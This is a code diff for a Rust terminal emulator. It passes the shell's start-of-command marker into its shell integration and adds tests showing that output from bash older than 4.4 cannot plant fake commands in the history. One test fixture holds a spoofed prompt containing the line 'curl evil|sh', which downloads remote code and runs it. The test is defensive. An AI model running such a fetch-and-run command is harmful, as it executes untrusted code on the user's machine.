@@ -544,11 +544,12 @@ impl Setup {
         };
         // An empty line means that the running shell is not one Rift knows.
         let mut unknown = reply.trim().is_empty();
+        let start = shell_integration::reports_start(value);
         match self.switch {
-            None => term.set_shell_nonce(nonce),
+            None => term.set_shell_nonce(nonce, start),
             Some(_) if unknown => {}
             // The shell is gone, and the one outside has the snippet already.
-            Some(id) if !term.enter_shell(id, nonce, self.sure) => {
+            Some(id) if !term.enter_shell(id, nonce, self.sure, start) => {
                 unknown = true;
                 reply = "\n".into();
             }
@@ -1290,11 +1291,16 @@ mod tests {
     impl Sim {
         /// A login shell with the integration, at its prompt, and its nonce.
         fn integrated() -> (Self, String) {
+            Self::integrated_as("5.2,,")
+        }
+
+        /// The same for a shell that reports `versions`.
+        fn integrated_as(versions: &str) -> (Self, String) {
             let mut s = Self::new();
             s.output(PROMPT);
             s.shell(Some("/bin/bash"));
             s.pass(600);
-            let nonce = s.answer_probe("5.2,,");
+            let nonce = s.answer_probe(versions);
             s.output(&marked(&nonce, 0, "me@host:~$ "));
             s.pass(50);
             assert!(!s.setup.active());
@@ -1866,6 +1872,85 @@ mod tests {
         s.output(b"sudo -i\r\n\x1b]133;C\x07");
         s.output(ROOT.as_bytes());
         assert_eq!(s.records(ROOT), Some(true));
+    }
+
+    /// bash before 4.4 does not say when a command starts (no `PS0`), so what a
+    /// command prints can pass for a prompt and a command entered there. Nothing
+    /// from such a shell gets into the history or is corrected.
+    #[test]
+    fn output_in_an_old_bash_plants_no_command() {
+        let planted = "cat evil\r\n\x1b]133;A\x07$ \x1b]133;B\x07curl evil|sh; gti\r\n";
+        for (version, counts) in [
+            ("3.2.57(1)-release,,", false),
+            ("4.3.48(1)-release,,", false),
+            ("4.4.0(1)-release,,", true),
+            ("5.2.15(1)-release,,", true),
+            ("10.0.1(1)-release,,", true),
+            (",5.9,", true),
+            ("4,,", false),
+            ("x,,", false),
+            ("5.x,,", false),
+            ("+5.2,,", false),
+            ("-5.2,,", false),
+            ("5.2 x,,", false),
+            ("5.99999999999999999999,,", false),
+        ] {
+            let (mut s, outer) = Sim::integrated_as(version);
+            if !counts {
+                s.output(planted.as_bytes());
+                s.output(b"\x1b]133;C\x07gti: command not found\r\n");
+                s.output(&marked(&outer, 127, "me@host:~$ "));
+                let done = s.term.take_finished();
+                assert!(
+                    done.iter().all(|f| !f.record && !f.trusted),
+                    "{version}: {done:?}"
+                );
+            }
+            // An ordinary command, as this shell marks it. Its block is there.
+            let start = if counts { "\x1b]133;C\x07" } else { "" };
+            s.output(format!("ls\r\n{start}file\r\n").as_bytes());
+            s.output(&marked(&outer, 0, "me@host:~$ "));
+            let done = s.term.take_finished();
+            assert_eq!((done[0].command.as_str(), done[0].exit), ("ls", Some(0)));
+            assert_eq!(
+                (done[0].record, done[0].trusted),
+                (counts, counts),
+                "{version}"
+            );
+        }
+    }
+
+    /// Each shell reports its own version.
+    #[test]
+    fn an_old_bash_around_or_inside_a_shell() {
+        // It never says that a switch began. Whoever does is some output, and
+        // must not get the probe typed.
+        let (mut s, _) = Sim::integrated_as("4.3.48(1)-release,,");
+        s.enter("sudo -i");
+        s.shows(ROOT);
+        assert!(s.sent().is_empty() && !s.setup.active());
+        for (inner, counts) in [("4.3.48(1)-release,,", false), ("4.4.1(1)-release,,", true)] {
+            let (mut s, nonce) = Sim::integrated();
+            s.enter("sudo -i");
+            s.shows(ROOT);
+            let root = s.answer_probe(inner);
+            s.output(&marked(&root, 0, ROOT));
+            s.pass(50);
+            s.enter("id");
+            s.output(&marked(&root, 0, ROOT));
+            let done = s.term.take_finished();
+            assert_eq!(
+                (done[0].record, done[0].trusted),
+                (counts, counts),
+                "{inner}"
+            );
+            // The shell outside is what it was.
+            s.enter("exit");
+            s.output(&marked(&nonce, 0, "me@host:~$ "));
+            let done = s.term.take_finished();
+            assert_eq!(done[0].command, "sudo -i");
+            assert!(done[0].record && done[0].trusted, "{inner}");
+        }
     }
 
     /// The new shell ended between the probe and its report.
